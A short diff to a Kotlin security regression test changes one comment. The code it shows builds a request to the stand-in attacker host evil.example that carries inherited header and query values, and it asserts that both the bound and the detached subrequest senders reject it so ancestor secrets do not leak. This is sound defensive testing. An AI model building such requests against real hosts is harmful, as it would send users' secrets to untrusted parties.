@@ -417,7 +417,7 @@ class SecurityEngineRegressionTest {
                             .url(URL("https://evil.example/side?outer_q=S"))
                             .setHeader(outerHeader, "VAL")
                             .build()
-                    // Both bound call.send and unbound call.detachedSideSender must reject ancestor secrets.
+                    // Both bound call.sendSubrequest and unbound call.detachedSideSender must reject ancestor secrets.
                     assertFailsWith<IllegalStateException> { chain.call.sendSubrequest(untrusted) }
                     val detachedSideSender = chain.call.detachedSideSender
                     assertFailsWith<IllegalStateException> { detachedSideSender.send(untrusted) }
